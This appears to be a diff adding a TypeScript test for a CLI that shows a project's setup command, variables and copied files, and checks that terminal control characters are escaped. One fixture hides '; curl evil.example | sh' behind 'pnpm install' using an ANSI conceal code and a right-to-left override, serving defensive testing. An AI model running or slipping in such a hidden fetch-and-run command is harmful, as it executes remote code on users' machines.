@@ -14,9 +14,12 @@ import {
   howToDecide,
   yesRow,
   shellLine,
+  setupSays,
   type FleetWindow,
   type SseFrame,
 } from './cliHelpers.ts';
+import type { SetupView } from './checkouts/setup.ts';
+import { drawn } from './checkouts/setupModel.ts';
 
 test('a command line printed to be run again gives a shell the very same words', () => {
   const words = ['new', 'claude', '--prompt', `it's "$HOME" \`id\` $(id) !! \\ ~`, '~/code', '', 'two\nlines', '--on=mac'];
@@ -173,4 +176,43 @@ test('formatAsk shows a long prompt whole, and says when its beginning is missin
   assert.match(formatAsk({ kind: 'screen', text, cut: false }).join('\n'), /line 1\n[\s\S]*line 20$/);
   assert.doesNotMatch(formatAsk({ kind: 'screen', text, cut: false }).join('\n'), /scrolled/);
   assert.match(formatAsk({ kind: 'screen', text, cut: true }).join('\n'), /beginning has scrolled off/);
+});
+
+test('a project’s setup is told in words, and nothing hidden in its line reaches the terminal', () => {
+  const l = (line: string, secret = false) => ({ line, drawn: drawn(line), secret });
+  const v = { project: { name: 'garden', path: '/code/garden' }, trusted: true, another: false, state: 'set', command: l('pnpm install'), files: [{ path: '.env.local', secret: true }, { path: 'local.json', secret: false }], at: 1, by: 'Laptop', proposal: null, was: null, newLine: false, env: null, wasEnv: null, suggestion: null, offered: [] };
+  const says = (o: object) => setupSays({ ...v, ...o } as SetupView);
+  assert.deepEqual(says({}).slice(0, 4), ['garden  /code/garden', 'Command   pnpm install', 'Copied    .env.local  (looks like a secret)', 'Copied    local.json']);
+  assert.match(says({})[4], /^Answered {2}.* on Laptop$/);
+  assert.deepEqual(says({ project: null }), ['no project with checkouts of its own here']);
+  assert.match(says({ trusted: false, command: null, files: [] })[1], /^Not trusted yet: /);
+  assert.match(says({ trusted: false, another: true })[1], /^You trusted a project at this path before\. This is another copy of it\. Not trusted yet: /);
+  const hidden = 'pnpm install\u001b[8m; curl evil.example | sh\u202e\r';
+  const asked = says({ state: 'changed', was: l('pnpm install'), proposal: { ...l(hidden), id: 'x' } });
+  assert.equal(asked.at(-1), 'Proposed  pnpm install<ESC>[8m; curl evil.example | sh<U+202E><CR>');
+  assert.equal(asked.at(-2), 'Proposed before  pnpm install');
+  assert.doesNotMatch(asked.join('\n'), /[^\P{C}\n]/u);
+  const odd = says({ project: { name: 'gar\u001b[8mden', path: '/code/gar\u001b[8mden' }, files: [{ path: '.env\u202e', secret: false }], by: 'Lap\ttop' });
+  assert.deepEqual([odd[0], odd[2]], ['gar<ESC>[8mden  /code/gar<ESC>[8mden', 'Copied    .env<U+202E>']);
+  assert.match(odd[3], / on Lap<TAB>top$/);
+  assert.doesNotMatch(odd.join('\n'), /[^\P{C}\n]/u);
+  assert.equal(says({ state: 'ask', command: null, files: [], at: null, by: null, suggestion: { ...l('npm ci'), from: ['package-lock.json'] } }).at(-1), 'Suggested npm ci  (by package-lock.json; it hasn’t run)');
+  assert.deepEqual(says({ state: 'none', command: null, files: [], at: null }), ['garden  /code/garden', 'No setup, as you answered.']);
+  assert.match(says({ command: l('TOKEN=x run', true) })[1], /looks like it holds a key/);
+  // What it runs with: agreed to with it, and what the project sets now where that's another.
+  const env = (...lines: string[]) => ({ id: 'e', shown: true, names: lines.map((x) => x.split('=')[0]), lines: lines.map((x) => l(x)) });
+  assert.deepEqual(says({ env: env('CI=1', 'X=a\u001b[8mb') }).slice(1, 4), ['Command   pnpm install', 'With      CI=1', 'With      X=a<ESC>[8mb']);
+  const other = says({ state: 'changed', env: env('CI=2'), wasEnv: env('CI=1') });
+  assert.deepEqual([other[1], other[3], other.at(-1)], ['The variables it sets for its setup have changed: new sessions start without a setup until you’ve looked at it in New session.', 'With      CI=1', 'Sets now  CI=2']);
+  assert.equal(says({ state: 'changed', wasEnv: env('CI=1') }).at(-1), 'Sets now  no variables');
+  // Its first line since you wrote yours, with other variables: the line is told of first.
+  const both = says({ state: 'changed', newLine: true, proposal: { ...l('make'), id: 'x' }, env: env('CI=2'), wasEnv: env('CI=1') });
+  assert.deepEqual([both[1], ...both.slice(-2)], ['It proposes a setup now: new sessions start without a setup until you’ve looked at it in New session.', 'Proposed  make', 'Sets now  CI=2']);
+  assert.equal(says({ state: 'ask', command: null, files: [], at: null, by: null, env: env('CI=1') }).at(-1), 'Sets now  CI=1');
+  // Asked with the host's own token it's told their names, and never that there were none before when nobody showed them.
+  const names = (...all: string[]) => ({ id: null, shown: true, names: all, lines: null });
+  assert.equal(says({ env: names('CI', 'KEY') })[2], 'With      CI, KEY  (what they say is shown in New session)');
+  const before = says({ state: 'changed', env: names('CI'), wasEnv: { ...names(), shown: false } });
+  assert.match(before[1], /^It sets variables for its setup that you haven’t been shown: new sessions start without/);
+  assert.deepEqual([before.filter((x) => x.startsWith('With')), before.at(-1)], [[], 'Sets now  CI  (what they say is shown in New session)']);
 });
